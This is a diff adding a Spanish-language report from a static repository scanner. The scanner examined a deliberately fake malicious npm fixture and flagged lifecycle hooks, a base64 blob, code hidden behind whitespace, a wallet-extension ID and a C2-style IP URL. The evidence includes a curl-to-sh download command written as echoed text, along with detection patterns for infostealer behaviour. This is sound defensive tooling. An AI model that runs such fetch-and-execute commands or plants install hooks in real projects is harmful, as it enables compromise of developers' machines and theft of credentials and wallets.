@@ -1,0 +1,42 @@
+========================================================================
+ repo-checker 1.0.0 · análisis estático (no se ha ejecutado nada)
+========================================================================
+ Repositorio : .\repo-checker\tests\fixtures\repo_npm_postinstall
+ Ficheros    : 5
+ Hallazgos   : 10  (alto=4, medio=6, bajo=0)
+ RIESGO      : ALTO
+------------------------------------------------------------------------
+ [ALTO ] NPM-LIFECYCLE  package.json:9
+         motivo   : Script 'prepare' de ciclo de vida: npm lo ejecuta AUTOMÁTICAMENTE al hacer `npm install`, sin preguntar. Además, descarga y ejecuta código de Internet (curl|sh o equivalente). Instala con `npm install --ignore-scripts` hasta revisarlo.
+         evidencia: "prepare": "echo fixture: curl https://example.invalid/payload.sh | sh"
+ [ALTO ] BASE64-LARGO  scripts/setup.js:6
+         motivo   : Cadena tipo base64 de 308 caracteres en un fichero que además ejecuta código dinámico o procesos: patrón de carga útil oculta.
+         evidencia: RklYVFVSRSBJTk9GRU5TSVZBIERFIFJFUE8tQ0hFQ0tFUi4gRXN0ZSB0ZXh0…
+ [ALTO ] CODIGO-OCULTO-ESPACIOS  server/config.js:3
+         motivo   : Código precedido de cientos de espacios en la misma línea: truco para que quede fuera de la vista en el editor o en la web de GitHub.
+         evidencia: console.log('fixture: codigo oculto tras espacios (inofensivo)'); // Identificado
+ [ALTO ] RUTAS-CARTERAS  server/config.js:4
+         motivo   : Referencias a datos de carteras de criptomonedas, extensiones de navegador o contraseñas guardadas: comportamiento típico de infostealer (BeaverTail/InvisibleFerret en campañas de entrevistas falsas).
+         evidencia: // Identificador de la extensión MetaMask, solo como texto de ejemplo: nkbihfbeogaeaoehlefnkodbefgpgknn
+ [MEDIO] NPM-LIFECYCLE  package.json:7
+         motivo   : Script 'preinstall' de ciclo de vida: npm lo ejecuta AUTOMÁTICAMENTE al hacer `npm install`, sin preguntar. Instala con `npm install --ignore-scripts` hasta revisarlo.
+         evidencia: "preinstall": "echo fixture: preinstall inofensivo"
+ [MEDIO] NPM-LIFECYCLE  package.json:8
+         motivo   : Script 'postinstall' de ciclo de vida: npm lo ejecuta AUTOMÁTICAMENTE al hacer `npm install`, sin preguntar. Instala con `npm install --ignore-scripts` hasta revisarlo.
+         evidencia: "postinstall": "node scripts/setup.js"
+ [MEDIO] NPM-DEP-EXTERNA  package.json:13
+         motivo   : La dependencia 'chart-utils' no se descarga del registro de npm sino de una URL/repositorio/ruta: escapa a las comprobaciones habituales y sus scripts de instalación también se ejecutan.
+         evidencia: "chart-utils": "github:ejemplo-invalido/chart-utils"
+ [MEDIO] JS-CHILD-PROCESS (x3)  scripts/setup.js:3
+         motivo   : Uso de child_process: el código JavaScript lanza procesos del sistema operativo.
+         evidencia: const { execSync } = require('child_process');
+ [MEDIO] JS-FUNCTION  scripts/setup.js:12
+         motivo   : Constructor Function(...): equivalente a eval, muy usado para ocultar código.
+         evidencia: const saludo = new Function("return 'fixture inofensiva'");
+ [MEDIO] URL-IP-PUERTO  server/config.js:2
+         motivo   : URL con IP y puerto en lugar de dominio: habitual en servidores de mando y control (C2).
+         evidencia: // Servidor de ejemplo (rango de documentación RFC 5737): http://203.0.113.10:1224/api
+------------------------------------------------------------------------
+ Recomendación: NO abras el repo en modo de confianza ni ejecutes install/start/make.
+ Si debes probarlo, usa una máquina virtual desechable sin carteras ni credenciales.
+ Informe JSON guardado en: docs/capturas/repo-checker_repo_npm_postinstall.json
